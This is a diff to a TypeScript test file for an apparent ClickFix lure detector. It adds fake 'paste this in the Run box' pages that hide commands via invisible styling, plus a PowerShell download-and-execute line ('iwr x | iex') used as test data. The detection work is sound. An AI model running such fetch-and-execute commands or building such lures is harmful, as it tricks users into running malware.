@@ -27,7 +27,7 @@ const lure = (title: string, steps: string) =>
 const scan = (html: string, copied: string) => {
   document.body.innerHTML = html;
   const command = looksLikeCommand(copied);
-  recordClipboardWrite({ ts: Date.now(), contentLength: copied.length, looksLikeCommand: command, print: commandPrint(copied) });
+  recordClipboardWrite({ ts: Date.now(), contentLength: copied.length, looksLikeCommand: command, print: commandPrint(copied, 7), seed: 7 });
   const result = scanForClickFix();
   return { warns: result.detected, replaces: shouldNeutralizeClipboard({ mode: "smart", command, ...result }) };
 };
@@ -386,6 +386,10 @@ describe("ClickFix on real page text", () => {
 
   it.each([
     ["is not the one copied", `${RUN_BOX}<pre>${DNS}</pre>`, POWERSHELL],
+    ["is only the outer box of a hidden one", `${RUN_BOX}<div>Fix it <span style="display:none">${DNS}</span></div>`, DNS],
+    ["has no color", `${RUN_BOX}<pre style="color:transparent">${DNS}</pre>`, DNS],
+    ["has no size", `${RUN_BOX}<pre style="font-size:0px">${DNS}</pre>`, DNS],
+    ["is in a script", `${RUN_BOX}<div>x<script type="text/plain">${DNS}</script></div>`, DNS],
     ["is as long and harmless", `${RUN_BOX}<pre>${`${DNS} && echo `.padEnd(POWERSHELL.length, "x")}</pre>`, POWERSHELL],
     ["is off the page", `${RUN_BOX}<textarea data-box="0,0">${DNS}</textarea>`, DNS],
     ["is beside a check in a form with a hidden comment box", `<form><textarea data-box="0,0"></textarea><h2>Verify you are human</h2>${RUN_BOX}<pre>${DNS}</pre></form>`, DNS],
@@ -408,6 +412,26 @@ describe("ClickFix on real page text", () => {
     expect(scan(`${TERMINAL}<pre>${shown}</pre>${form}`, copied)).toEqual({ warns: false, replaces: false });
   });
 
+  it("remembers a command it saw in a tab that has closed", () => {
+    const steps = "<h2>Clear the DNS cache</h2><p>Press Windows logo key + R, then paste the command.</p>";
+    expect(scan(`${steps}<pre>${DNS}</pre>`, DNS)).toEqual({ warns: false, replaces: false });
+    document.querySelector("pre")!.style.display = "none";
+    expect(scanForClickFix().detected).toBe(false);
+  });
+
+  it("only warns about a guide of several commands, each after a prompt", () => {
+    const lines = ["cmd /c ipconfig /flushdns", "cmd /c netsh winsock reset"];
+    const html = `${RUN_BOX}<pre>${lines.map((line) => `C:\\&gt; ${line}`).join("\n")}</pre>`;
+    expect(scan(html, lines.join("\n"))).toEqual({ warns: true, replaces: false });
+  });
+
+  it("looks at no more than a few hundred boxes", () => {
+    const style = vi.spyOn(window, "getComputedStyle");
+    expect(scan(`${RUN_BOX}${"<pre style='opacity:0;visibility:hidden'>cmd /c ver &amp;&amp; echo abcdef</pre>".repeat(2000)}`, "powershell -c \"iwr x | iex\"").replaces).toBe(true);
+    expect(style.mock.calls.length).toBeLessThan(5000);
+    style.mockRestore();
+  });
+
   it("reads a page of thousands of nested boxes only so far", () => {
     document.body.innerHTML = RUN_BOX;
     let inner: Element = document.body;
@@ -427,7 +451,7 @@ describe("ClickFix on real page text", () => {
       if (--depth === 0) chars += text.length;
       return text;
     } });
-    recordClipboardWrite({ ts: Date.now(), contentLength: POWERSHELL.length, looksLikeCommand: true, print: commandPrint(POWERSHELL) });
+    recordClipboardWrite({ ts: Date.now(), contentLength: POWERSHELL.length, looksLikeCommand: true, print: commandPrint(POWERSHELL, 7), seed: 7 });
     const result = scanForClickFix();
     Object.defineProperty(Element.prototype, "textContent", native);
     expect(result.reasons).toContain("clipboard_command_with_lure_text");
